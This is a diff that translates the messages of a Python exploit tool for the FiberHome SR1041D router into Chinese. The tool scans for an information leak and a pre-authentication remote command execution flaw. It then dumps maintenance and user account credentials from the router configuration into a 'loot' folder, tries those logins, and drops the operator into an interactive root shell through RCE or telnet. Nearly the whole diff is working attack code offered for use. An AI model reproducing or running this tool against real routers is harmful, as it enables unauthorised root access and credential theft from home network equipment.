@@ -19,6 +19,14 @@ ROOT = Path(__file__).resolve().parent
 sys.path.insert(0, str(ROOT))
 import fh
 
+默认IP = ""
+默认网页用户名 = ""
+默认网页密码 = ""
+默认root密码 = ""
+默认telnet密钥 = ""
+默认超时 = 15
+默认输出目录 = "loot"
+
 UA = fh.UA
 CONFIG_PATH = "/var/InternetGatewayDevice/DeviceInfo/X_FH_Account/X_FH_WebUserInfo/property.conf"
 ACCOUNT_FIELDS = [
@@ -28,6 +36,21 @@ ACCOUNT_FIELDS = [
     "WebPassword",
     "Enable",
 ]
+ACCOUNT_LABELS = {
+    "WebSuperUsername": "维护账号",
+    "WebSuperPassword": "维护密码",
+    "WebUsername": "用户账号",
+    "WebPassword": "用户密码",
+    "Enable": "启用",
+}
+
+
+class 中文参数解析器(argparse.ArgumentParser):
+    def format_usage(self):
+        return super().format_usage().replace("usage: ", "用法：", 1)
+
+    def format_help(self):
+        return super().format_help().replace("usage: ", "用法：", 1)
 
 
 def normalize_target(value):
@@ -35,7 +58,7 @@ def normalize_target(value):
         value = "http://" + value
     parts = urllib.parse.urlsplit(value)
     if not parts.hostname:
-        raise ValueError("invalid target")
+        raise ValueError("无效目标")
     return "%s://%s" % (parts.scheme, parts.netloc), parts.hostname
 
 
@@ -152,14 +175,14 @@ def login_candidates(args, accounts):
     seen = set()
     result = []
     if args.web_user and args.web_password:
-        result.append((args.web_user, args.web_password, "provided"))
+        result.append((args.web_user, args.web_password, "手动输入"))
         seen.add((args.web_user, args.web_password))
     if args.web_user and not args.web_password:
         for user_field, pass_field in (("WebUsername", "WebPassword"), ("WebSuperUsername", "WebSuperPassword")):
             if accounts.get(user_field) == args.web_user:
                 pair = (accounts[user_field], accounts.get(pass_field, ""))
                 if pair[1] and pair not in seen:
-                    result.append((pair[0], pair[1], "config"))
+                    result.append((pair[0], pair[1], "配置提取"))
                     seen.add(pair)
     for user_field, pass_field in (("WebUsername", "WebPassword"), ("WebSuperUsername", "WebSuperPassword")):
         user = accounts.get(user_field)
@@ -169,7 +192,7 @@ def login_candidates(args, accounts):
         pair = (user, password)
         if pair in seen:
             continue
-        result.append((user, password, "config"))
+        result.append((user, password, "配置提取"))
         seen.add(pair)
     return result
 
@@ -210,7 +233,7 @@ def telnet_shell(host, password, key):
 
 
 def rce_shell(base, host, timeout):
-    print("RCE shell: commands run as root. Type exit to quit.")
+    print("RCE shell：命令以 root 权限执行，输入 exit 退出。")
     while True:
         try:
             line = input("rce@%s:/# " % host)
@@ -232,39 +255,42 @@ def rce_shell(base, host, timeout):
 
 
 def main():
-    parser = argparse.ArgumentParser(description="FiberHome SR1041D one-shot vulnerability scanner and shell")
-    parser.add_argument("target", nargs="?", help="router IP or URL")
-    parser.add_argument("-i", "--interactive", action="store_true", help="prompt for missing values")
-    parser.add_argument("--web-user", "--username", dest="web_user", help="Web username")
-    parser.add_argument("--web-password", "--password", dest="web_password", help="Web password")
-    parser.add_argument("--root-password", "--root-pass", dest="root_password", help="root/telnet password")
-    parser.add_argument("--telnet-key", help="device telnet enable key")
-    parser.add_argument("--loot", default="loot", help="local output directory")
-    parser.add_argument("--timeout", type=int, default=15, help="HTTP timeout")
-    parser.add_argument("--show-secrets", action="store_true", help="print extracted passwords")
+    parser = 中文参数解析器(description="FiberHome SR1041D 一键漏洞扫描与 shell", add_help=False)
+    parser._positionals.title = "位置参数"
+    parser._optionals.title = "选项"
+    parser.add_argument("-h", "--help", action="help", help="显示帮助并退出")
+    parser.add_argument("target", nargs="?", default=默认IP or None, help="路由器 IP 或 URL")
+    parser.add_argument("-i", "--interactive", action="store_true", help="缺少参数时进行询问")
+    parser.add_argument("--web-user", "--username", dest="web_user", help="网页用户名")
+    parser.add_argument("--web-password", "--password", dest="web_password", help="网页密码")
+    parser.add_argument("--root-password", "--root-pass", dest="root_password", help="root/telnet 密码")
+    parser.add_argument("--telnet-key", help="telnet 开启密钥")
+    parser.add_argument("--loot", default=默认输出目录, help="本地输出目录")
+    parser.add_argument("--timeout", type=int, default=默认超时, help="HTTP 超时时间")
+    parser.add_argument("--show-secrets", action="store_true", help="打印提取到的密码")
     shell_group = parser.add_mutually_exclusive_group()
-    shell_group.add_argument("--shell", dest="shell", action="store_true", default=None, help="open a shell after scanning")
-    shell_group.add_argument("--no-shell", dest="shell", action="store_false", help="do not open a shell")
+    shell_group.add_argument("--shell", dest="shell", action="store_true", default=None, help="扫描后进入 shell")
+    shell_group.add_argument("--no-shell", dest="shell", action="store_false", help="扫描后不进入 shell")
     args = parser.parse_args()
     interactive = args.interactive or args.target is None
     if interactive and not args.target:
         while True:
-            args.target = ask("请输入路由器 IP: ")
+            args.target = ask("请输入路由器 IP：")
             if args.target:
                 break
             print("IP 不能为空")
             if not sys.stdin.isatty():
-                parser.error("target is required")
+                parser.error("需要路由器 IP")
     if not args.target:
-        parser.error("target is required")
+        parser.error("需要路由器 IP")
 
     base, host = normalize_target(args.target)
-    web_user = args.web_user or os.environ.get("ROUTER_USER")
-    web_password = args.web_password or os.environ.get("ROUTER_PASS")
-    root_password = args.root_password or os.environ.get("TARGET_PASS")
-    telnet_key = args.telnet_key or os.environ.get("TELNET_KEY")
+    web_user = args.web_user or os.environ.get("ROUTER_USER") or 默认网页用户名
+    web_password = args.web_password or os.environ.get("ROUTER_PASS") or 默认网页密码
+    root_password = args.root_password or os.environ.get("TARGET_PASS") or 默认root密码
+    telnet_key = args.telnet_key or os.environ.get("TELNET_KEY") or 默认telnet密钥
     if interactive and web_user and not web_password:
-        web_password = ask_secret("Web 密码: ")
+        web_password = ask_secret("网页密码：")
 
     stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
     slug = re.sub(r"[^A-Za-z0-9_.-]+", "_", host)
@@ -278,7 +304,7 @@ def main():
         "timestamp": datetime.now().isoformat(timespec="seconds"),
         "findings": {},
     }
-    print("[+] target: %s" % base)
+    print("[+] 目标：%s" % base)
 
     fh.set_base(base)
     status, body = fh.call("get_web_config", timeout=args.timeout)
@@ -291,10 +317,10 @@ def main():
     if info:
         report["findings"]["info_leak"] = {"vulnerable": True, "data": info}
         write_private(loot_dir / "web_config.json", json.dumps(info, ensure_ascii=False, indent=2) + "\n")
-        print("[+] info leak: %s %s %s" % (info.get("modeName", "?"), info.get("SoftwareVersion", "?"), info.get("operatorsname", "?")))
+        print("[+] 信息泄露：%s %s %s" % (info.get("modeName", "?"), info.get("SoftwareVersion", "?"), info.get("operatorsname", "?")))
     else:
         report["findings"]["info_leak"] = {"vulnerable": False, "status": status, "body": body[:500]}
-        print("[-] info leak: no response")
+        print("[-] 信息泄露：无响应")
 
     marker = "AUTOPWN_%s" % os.urandom(6).hex()
     rce_status, rce_output = rce_exec(base, "echo %s" % marker, args.timeout)
@@ -304,7 +330,7 @@ def main():
         "status": rce_status,
         "sample": rce_output[:300],
     }
-    print("[+] pre-auth rce" if rce_ok else "[-] pre-auth rce: no marker")
+    print("[+] 预认证 RCE" if rce_ok else "[-] 预认证 RCE：未发现标记")
 
     telnet_enabled = False
     if telnet_key:
@@ -317,7 +343,7 @@ def main():
         }
     telnet_open = check_telnet(host)
     report["findings"]["telnet"] = {"open": telnet_open, "enabled": telnet_enabled}
-    print("[+] telnet: open" if telnet_open else "[-] telnet: closed")
+    print("[+] telnet：开放" if telnet_open else "[-] telnet：关闭")
 
     accounts = {}
     if rce_ok:
@@ -330,15 +356,15 @@ def main():
                 "extracted": True,
                 "accounts": accounts,
             }
-            print("[+] config: extracted %d fields" % len(accounts))
+            print("[+] 配置：提取到 %d 个字段" % len(accounts))
         else:
             report["findings"]["config"] = {"extracted": False, "sample": config_output[:500]}
-            print("[-] config: extraction failed")
+            print("[-] 配置：提取失败")
 
     if interactive and not accounts and not (web_user and web_password):
-        web_user = ask("Web 用户名（留空跳过 Web 登录）: ")
+        web_user = ask("网页用户名（留空跳过网页登录）：")
         if web_user:
-            web_password = ask_secret("Web 密码: ")
+            web_password = ask_secret("网页密码：")
     args.web_user = web_user
     args.web_password = web_password
 
@@ -350,57 +376,58 @@ def main():
         result["source"] = source
         login_result = result
         if result.get("success"):
-            print("[+] web login: %s" % username)
+            print("[+] 网页登录：%s" % username)
             break
     if login_result is None:
         report["findings"]["web_login"] = {"attempted": False}
-        print("[-] web login: no credentials")
+        print("[-] 网页登录：没有可用凭据")
     else:
         report["findings"]["web_login"] = login_result
         if not login_result.get("success"):
-            print("[-] web login: failed")
+            print("[-] 网页登录：失败")
 
     if accounts:
-        lines = ["%s: %s" % (field, accounts.get(field, "")) for field in ACCOUNT_FIELDS]
+        lines = ["%s：%s" % (ACCOUNT_LABELS.get(field, field), accounts.get(field, "")) for field in ACCOUNT_FIELDS]
         write_private(loot_dir / "credentials.txt", "\n".join(lines) + "\n")
         if args.show_secrets:
             print("\n".join(lines))
         else:
-            print("[+] credentials saved: %s" % (loot_dir / "credentials.txt"))
+            print("[+] 凭据已保存：%s" % (loot_dir / "credentials.txt"))
 
     summary = [
-        "target: %s" % base,
-        "timestamp: %s" % report["timestamp"],
-        "info leak: %s" % bool(info),
-        "rce: %s" % rce_ok,
-        "telnet open: %s" % telnet_open,
-        "config: %s" % bool(accounts),
-        "web login: %s" % bool(login_result and login_result.get("success")),
+        "目标：%s" % base,
+        "时间：%s" % report["timestamp"],
+        "信息泄露：%s" % bool(info),
+        "RCE：%s" % rce_ok,
+        "telnet 开放：%s" % telnet_open,
+        "配置：%s" % bool(accounts),
+        "网页登录：%s" % bool(login_result and login_result.get("success")),
     ]
     write_private(loot_dir / "findings.txt", "\n".join(summary) + "\n")
     write_private(loot_dir / "report.json", json.dumps(report, ensure_ascii=False, indent=2) + "\n")
-    print("[+] loot: %s" % loot_dir)
+    print("[+] 输出目录：%s" % loot_dir)
 
     interactive_shell = args.shell if args.shell is not None else sys.stdin.isatty()
     if not interactive_shell:
         return 0
-    if interactive and not root_password and (rce_ok or telnet_open or telnet_key):
-        label = "root/telnet 密码（留空用 RCE shell）: " if rce_ok else "root/telnet 密码（留空跳过 shell）: "
+    logged_in = bool(login_result and login_result.get("success"))
+    if interactive and not root_password and not logged_in and (rce_ok or telnet_open or telnet_key):
+        label = "root/telnet 密码（留空用 RCE shell）：" if rce_ok else "root/telnet 密码（留空跳过 shell）："
         root_password = ask_secret(label)
     if root_password and (telnet_open or telnet_key):
-        print("[+] opening telnet shell")
+        print("[+] 正在进入 telnet shell")
         code = telnet_shell(host, root_password, telnet_key)
         if code == 0:
             return 0
         if rce_ok:
-            print("[+] falling back to RCE shell")
+            print("[+] 改用 RCE shell")
             return rce_shell(base, host, args.timeout)
         return code
     if rce_ok:
         return rce_shell(base, host, args.timeout)
     if root_password:
         return telnet_shell(host, root_password, telnet_key)
-    print("[-] no shell: rce unavailable and no root password")
+    print("[-] 无法进入 shell：RCE 不可用且没有 root 密码")
     return 1
 
 
